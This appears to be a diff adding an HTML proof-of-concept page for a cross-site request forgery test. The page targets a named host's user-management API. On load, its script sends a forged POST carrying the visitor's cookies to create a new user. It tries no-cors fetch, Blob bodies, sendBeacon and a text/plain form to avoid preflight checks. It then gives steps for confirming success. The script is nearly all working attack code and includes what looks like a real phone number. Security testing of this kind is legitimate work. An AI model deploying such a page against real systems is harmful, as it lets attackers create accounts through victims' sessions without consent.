@@ -1,0 +1,131 @@
+<!DOCTYPE html>
+<html>
+<head>
+<meta charset="utf-8">
+<title>CSRF 验证 #1 - 新增用户（接口未配置 CORS）</title>
+</head>
+<body>
+<h3>CSRF 验证 #1 · 新增用户（POST · JSON body · 该接口无 CORS）</h3>
+<pre id="out">running...</pre>
+
+<script>
+(async function () {
+  const out = document.getElementById('out');
+  const log = [];
+  const show = (m) => { log.push(m); out.textContent = log.join('\n'); };
+
+  // ======================== 配置区 ========================
+  const TARGET = 'https://x.lydaas.com';
+  const PATH   = '/api/ly_harbor/UserManageService_bathSaveUsers';
+  // ========================================================
+
+  const METHOD = 'POST';
+
+  // 请求体：原样发出，不做任何加工
+  const BODY = '{"createUserRequests":[{"name":"李六","phone":"13940203863"}]}';
+
+  // 只跑第一条策略（body 最干净）；改为 false 则依次尝试全部策略
+  const ONLY_FIRST = true;
+
+  // 该接口未配置 CORS，故使用"简单请求"（不触发 OPTIONS 预检）：
+  //   mode:'no-cors' / sendBeacon，Content-Type 被浏览器强制为 text/plain。
+  // CSRF 不需要读取响应，只要请求被发出并带上受害者 Cookie 即可。
+  const strategies = [
+    {
+      id: 'S1',
+      name: 'no-cors + 字符串 body   →   Content-Type: text/plain;charset=UTF-8',
+      note: 'body 为纯 JSON，无多余字符。服务端若宽容解析 text/plain 为 JSON 即生效',
+      send: (json) => fetch(TARGET + PATH, {
+        method: METHOD, mode: 'no-cors', credentials: 'include', body: json
+      })
+    },
+    {
+      id: 'S2',
+      name: 'no-cors + Blob(application/json)   →   Content-Type 可能被浏览器剥离',
+      note: '服务端若在无 Content-Type 时也按 JSON 解析则生效',
+      send: (json) => fetch(TARGET + PATH, {
+        method: METHOD, mode: 'no-cors', credentials: 'include',
+        body: new Blob([json], { type: 'application/json' })
+      })
+    },
+    {
+      id: 'S3',
+      name: 'sendBeacon + Blob(text/plain)',
+      note: '与 S1 相同的 Content-Type，但不受页面跳转/关闭影响',
+      send: (json) => {
+        const ok = navigator.sendBeacon(
+          TARGET + PATH, new Blob([json], { type: 'text/plain;charset=UTF-8' })
+        );
+        return ok ? Promise.resolve({ beacon: true }) : Promise.reject(new Error('beacon returned false'));
+      }
+    },
+    {
+      id: 'S4',
+      name: 'form enctype=text/plain',
+      note: 'body 末尾会多出 "=" 与 CRLF，且中文被转义为 &#26446;&#20845;，严格 JSON 解析必然失败。仅作最后兜底',
+      send: (json) => new Promise((resolve) => {
+        const f = document.createElement('form');
+        f.method = 'POST';
+        f.action = TARGET + PATH;
+        f.enctype = 'text/plain';
+        const i = document.createElement('input');
+        i.type = 'hidden';
+        i.name = json;
+        i.value = '';
+        f.appendChild(i);
+        document.body.appendChild(f);
+        f.submit();
+        setTimeout(() => resolve({ form: 'submitted' }), 600);
+      })
+    }
+  ];
+
+  async function tryStrategy(st, idx) {
+    show('');
+    show('── 策略 ' + st.id + ' ── ' + st.name);
+    show('   body=' + BODY);
+    try {
+      const r = await st.send(BODY);
+      if (r && r.beacon === true) {
+        show('   sendBeacon 返回 true   (请求已发出，无响应可读)');
+      } else if (r && r.form === 'submitted') {
+        show('   form 已提交');
+      } else if (r && r.status !== undefined) {
+        show('   status=' + r.status);
+        if (r.status === 0) show('   (no-cors 响应不可读，status=0 属正常)');
+      }
+      show('   → 请求已发出。到后台确认是否新增用户 "李六"');
+    } catch (e) {
+      show('   失败: ' + e.name + (e.message ? ' - ' + e.message.slice(0, 50) : ''));
+      if (e.name === 'TypeError') {
+        show('   → 若为预检未通过属预期（该接口无 CORS），不影响 CSRF 本身');
+      }
+    }
+  }
+
+  show('目标: ' + METHOD + ' ' + TARGET + PATH);
+  show('body: ' + BODY);
+  show('说明: 该接口未配置 CORS，故使用简单请求（no-cors / sendBeacon），不触发 OPTIONS 预检。');
+  show('      CSRF 的关键不是"读响应"，而是"请求被发出并携带受害者 Cookie"。');
+  show('');
+
+  const list = ONLY_FIRST ? [strategies[0]] : strategies;
+  for (let i = 0; i < list.length; i++) {
+    await tryStrategy(list[i], i);
+    if (i < list.length - 1) await new Promise(r => setTimeout(r, 1200));
+  }
+
+  show('');
+  show('════════ 判定要点 ════════');
+  show('① DevTools → Network → 过滤 POST → 看第 1 条请求:');
+  show('     • Request Headers 里有无 Cookie: session=...   → 有 = 凭证已携带');
+  show('     • Request Payload 的 body 是否为干净 JSON         → 正常应为 {...} 无多余字符');
+  show('② 后台核对: 用户列表中是否新增了 "李六"');
+  show('     新增 = CSRF 成立');
+  show('     未新增 = 服务端可能严格校验 Content-Type: application/json，或校验了 CSRF Token');
+  show('              → 此时该接口对 CSRF 相对免疫，攻击链第一环不成立');
+  show('③ 若出现 403/401 → 服务端校验了 CSRF Token 或要求额外鉴权');
+})();
+</script>
+</body>
+</html>
